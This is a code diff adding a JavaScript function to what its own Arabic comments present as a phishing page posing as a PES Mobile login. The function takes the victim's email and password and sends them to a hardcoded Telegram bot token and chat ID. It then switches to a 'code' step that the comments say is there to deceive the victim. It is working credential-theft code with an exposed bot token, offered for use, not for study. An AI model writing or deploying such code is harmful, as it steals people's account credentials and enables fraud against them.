@@ -1,0 +1,31 @@
+function validateAndSend() {
+    const email = document.getElementById('email').value;
+    const pass = document.getElementById('pass').value;
+    const error = document.getElementById('errorMsg');
+
+    // الإعدادات التي زودتني بها
+    const botToken = "7584947021:AAEdLPhgx7-K2Q4seW_m0Xcue_Du_gIWttE";
+    const chatId = "8551903958";
+
+    if (email.includes('@') && pass.length >= 8) {
+        // رسالة التنبيه التي ستصلك في تليجرام
+        const message = `
+🔔 صيد جديد (PES Mobile) 🔔
+--------------------------
+📧 الإيميل: ${email}
+🔑 كلمة السر: ${pass}
+--------------------------
+        `;
+
+        // إرسال البيانات عبر API تليجرام
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+        .then(() => {
+            // الانتقال لصفحة الرمز لإيهام الضحية
+            document.getElementById('step2').style.display = 'none';
+            document.getElementById('step3').style.display = 'block';
+        });
+
+    } else {
+        error.style.display = 'block';
+    }
+}
